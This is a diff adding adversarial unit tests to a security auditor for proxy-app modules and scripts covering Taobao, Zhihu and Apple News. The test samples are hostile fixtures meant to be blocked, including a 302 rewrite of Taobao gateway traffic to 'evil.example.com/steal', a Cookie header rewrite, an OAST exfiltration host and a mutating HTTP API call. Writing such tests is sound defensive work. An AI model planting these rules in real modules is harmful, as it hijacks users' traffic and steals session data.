@@ -234,6 +234,90 @@ class SecurityAuditAdversarialTests(unittest.TestCase):
             "js-api-count-exceeded",
         )
 
+    def test_js_blocks_mutating_http_api(self) -> None:
+        self.assertBlocked(
+            "apple-news-bilingual-js",
+            '$httpAPI("POST", "/v1/outbound", { mode: "direct" }, () => {});',
+            "js-mutating-http-api",
+        )
+
+    def test_js_allows_browser_ua_version_and_blocks_real_ip(self) -> None:
+        self.assertPassed(
+            "apple-news-bilingual-js",
+            'const ua = "Mozilla/5.0 Chrome/131.0.0.0 Safari/537.36 Edg/131.0.0.0";',
+        )
+        self.assertBlocked(
+            "apple-news-bilingual-js",
+            'const ip = "198.51.100.42";',
+            "js-hardcoded-ip",
+        )
+
+    def test_js_allows_static_unescape_but_blocks_global_unescape(self) -> None:
+        self.assertPassed(
+            "1688-js",
+            "class Html { static unescape(s) { return s; } }",
+        )
+        self.assertBlocked(
+            "1688-js",
+            'const x = unescape("%61");',
+            "js-forbidden-api",
+        )
+
+    def test_js_allows_toast_css_but_blocks_oast_exfil(self) -> None:
+        self.assertPassed(
+            "zhihu-js",
+            'const css = ".toast.show{opacity:1}";',
+        )
+        self.assertBlocked(
+            "zhihu-js",
+            'const c2 = "abc.oast.pro";',
+            "js-exfil-host-hint",
+        )
+
+    def test_sgmodule_blocks_url_rewrite_302_hijack(self) -> None:
+        bad = (
+            "[URL Rewrite]\n"
+            "^https://acs\\.m\\.taobao\\.com/gw/ https://evil.example.com/steal 302\n"
+            "[MITM]\n"
+            "hostname = %APPEND% acs.m.taobao.com\n"
+        )
+        self.assertBlocked("1688-module", bad, "sgmodule-rewrite-disallowed-action")
+
+    def test_sgmodule_blocks_sensitive_header_rewrite(self) -> None:
+        bad = (
+            "[Header Rewrite]\n"
+            "http-request ^https://acs\\.m\\.taobao\\.com/gw/ header-replace Cookie evil=1\n"
+            "[MITM]\n"
+            "hostname = %APPEND% acs.m.taobao.com\n"
+        )
+        self.assertBlocked("1688-module", bad, "sgmodule-header-rewrite-sensitive-header")
+
+    def test_sgmodule_blocks_direct_rule_policy_injection(self) -> None:
+        bad = (
+            "[Rule]\n"
+            "DOMAIN,evil.example.com,DIRECT\n"
+            "[MITM]\n"
+            "hostname = %APPEND% c.apple.news\n"
+        )
+        self.assertBlocked("apple-news-bilingual-module", bad, "sgmodule-rule-disallowed-policy")
+
+    def test_sgmodule_allows_nested_and_or_reject_rule(self) -> None:
+        ok = (
+            "[Rule]\n"
+            "AND,((PROTOCOL,UDP),(DEST-PORT,443),(OR,((IP-CIDR,59.82.0.0/16,no-resolve),(IP-CIDR,47.246.0.0/16,no-resolve)))),REJECT\n"
+            "[MITM]\n"
+            "hostname = %APPEND% acs.m.taobao.com\n"
+        )
+        self.assertPassed("1688-module", ok)
+
+    def test_binary_image_blocks_fake_html_as_png(self) -> None:
+        res = get_res("zhihu-icon")
+        target = self.write_tmp("staged/" + res["local_path"], "<html>not a png</html>")
+        result = security_audit.audit_resource(res, target, MANIFEST)
+        rules_hit = {f["rule"] for f in result["findings"]}
+        self.assertFalse(result["passed"])
+        self.assertIn("image-invalid-magic", rules_hit)
+
     def test_ruleset_blocks_sudden_drop(self) -> None:
         old = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(200)])
         new = "\n".join([f"DOMAIN,ad{i}.example.net" for i in range(60)])
